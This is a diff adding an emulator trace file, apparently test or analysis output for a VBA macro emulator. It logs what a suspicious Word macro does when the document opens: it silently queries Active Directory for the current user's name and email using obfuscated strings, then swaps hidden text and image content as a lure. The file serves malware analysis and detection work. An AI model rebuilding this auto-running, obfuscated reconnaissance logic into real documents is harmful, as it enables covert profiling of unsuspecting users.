@@ -1,0 +1,28 @@
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:24::Document_Open , FullEvaluation    , Document_Open()
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:94::TOAbnQVb , FullEvaluation    , TOAbnQVb()
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:35::gDJXyXTs , FullEvaluation    , gDJXyXTs()
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:37::gDJXyXTs , EnvEmulation      , GetObject("LDAP://rootDSE")
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:37::gDJXyXTs , FullEvaluation    , Set obR = Object(LDAP://rootDSE)
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:38::gDJXyXTs , PartialEvaluation , Object(LDAP://rootDSE).Get("rootDomainNamingContext")
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:38::gDJXyXTs , PartialEvaluation , rtdns = Object(LDAP://rootDSE).Get("rootDomainNamingContext")
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:40::gDJXyXTs , EnvEmulation      , CreateObject("ADODB.Connection")
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:40::gDJXyXTs , FullEvaluation    , Set con = Object(ADODB.Connection)
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:41::gDJXyXTs , EnvEmulation      , CreateObject("ADODB.Command")
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:41::gDJXyXTs , FullEvaluation    , Set com = Object(ADODB.Command)
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:42::gDJXyXTs , FullEvaluation    , con.Provider = "ADsDSOObject"
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:43::gDJXyXTs , HostAction        , Object(ADODB.Connection).Open("Active Directory Provider")
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:44::gDJXyXTs , FullEvaluation    , Set com.ActiveConnection = Object(ADODB.Connection)
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:46::gDJXyXTs , EnvEmulation      , Environ("Username") -> "Public"
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:46::gDJXyXTs , PartialEvaluation , com.CommandText = "Select distinguishedName,mail From \'LDAP://" & Object(LDAP://rootDSE).Get("rootDomainNamingContext") & "\'" & " " & "w" & "h" & "e" & "r" & "e" & " " & "o" & "b" & "j" & "e" & "c" & "t" & "C" & "l" & "a" & "s" & "s" & "=" & "\'" & "u" & "s" & "e" & "r" & "\'" & " " & "a" & "n" & "d" & " " & "s" & "a" & "m" & "A" & "c" & "c" & "o" & "u" & "n" & "t" & "N" & "a" & "m" & "e" & "=" & "\'" & "Public" & "\'"
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:53::gDJXyXTs , FullEvaluation    , com.Properties(Chr(83) & Chr(101) & Chr(97) & Chr(114) & Chr(99) & Chr(104) & Chr(115) & Chr(99) & Chr(111) & Chr(112) & Chr(101)) = 2
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:54::gDJXyXTs , FullEvaluation    , Set ors = Object(ADODB.Command.Execute)
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:57::gDJXyXTs , PartialEvaluation , IF Not ors.EOF -> Not ors.EOF
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:63::gDJXyXTs , FullEvaluation    , Object(ADODB.Connection).Close()
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:64::gDJXyXTs , PartialEvaluation , IsNull(m)
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:64::gDJXyXTs , PartialEvaluation , IF Not IsNull(m) -> Not IsNull(m)
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:69::gDJXyXTs , FullEvaluation    , gDJXyXTs = Empty
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:26::Document_Open , FullEvaluation    , ActiveWindow.View = Empty
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:29::Document_Open , PartialEvaluation , Object(ActiveDocument).Bookmarks("Text")
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:29::Document_Open , FullEvaluation    , ActiveDocument.Bookmarks("Text").Range.Font.Hidden = false
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:30::Document_Open , PartialEvaluation , Object(ActiveDocument).Bookmarks("Image")
+VBA:1ddb43a2ab56b141082d1ed346f9703ec6ef9d15702017e7b1dd000915ed8261/ThisDocument.cls:30::Document_Open , FullEvaluation    , ActiveDocument.Bookmarks("Image").Range.Font.Hidden = true
